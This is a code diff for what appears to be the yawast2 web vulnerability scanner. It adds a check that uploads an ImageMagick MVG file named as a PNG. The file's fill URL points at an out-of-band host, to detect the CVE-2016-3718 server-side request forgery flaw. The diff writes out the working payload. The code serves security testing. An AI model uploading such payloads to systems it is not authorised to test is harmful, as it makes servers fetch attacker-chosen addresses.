@@ -9,6 +9,7 @@ import (
 
 	"github.com/adcaudill/yawast2/internal/httpx"
 	"github.com/adcaudill/yawast2/internal/inject"
+	"github.com/adcaudill/yawast2/internal/oob"
 	"github.com/adcaudill/yawast2/pkg/finding"
 )
 
@@ -73,6 +74,7 @@ func (u *uploader) imageCommandLast(ctx context.Context, stem string) {
 	for _, f := range u.imageCommand(ctx, stem) {
 		u.env.Emit(f)
 	}
+	u.imageFetch(ctx, stem)
 }
 
 // imageCommand uploads each image, named .png, with sleep(n): the upload's
@@ -114,4 +116,31 @@ func (u *uploader) imageCommand(ctx context.Context, stem string) []finding.Find
 			Key: g.cve, Evidence: ev})
 	}
 	return out
+}
+
+const ruleUploadImageFetch = "http.upload.image-fetch"
+
+// imageFetch, with --oob, uploads an MVG whose fill URL names the
+// out-of-band host: ImageMagick before 6.9.3-10 and 7.0.1-1 fetches what an
+// image's url: names (CVE-2016-3718), so anyone who can upload an image
+// makes the server request what it can reach. The lookup is the finding.
+func (u *uploader) imageFetch(ctx context.Context, stem string) {
+	if u.env.Settings.OOB == nil {
+		return
+	}
+	var payload string
+	sent := &inject.OOBProbe{}
+	host, ok := u.env.OOBHost(func(is []oob.Interaction) (finding.Finding, bool) {
+		ev := inject.OOBEvidence(sent, payload, is, map[string]string{"cve": "CVE-2016-3718", "form": u.form.page.String(),
+			"shown": "an uploaded MVG whose fill URL named the out-of-band host made the server look it up: the site's image " +
+				"processor fetches what an image names"})
+		return finding.Finding{RuleID: ruleUploadImageFetch, Confidence: inject.OOBConfidence(is), Location: u.location(), Evidence: ev}, true
+	})
+	if !ok {
+		return
+	}
+	payload = "push graphic-context\nviewbox 0 0 640 480\nfill 'url(http://" + host + "/yawast.jpg)'\npop graphic-context\n"
+	if ex, _, _ := u.send(ctx, upload{name: stem + "-fetch.png", ctype: "image/png", content: []byte(payload)}); ex != nil {
+		sent.Sent(ex)
+	}
 }
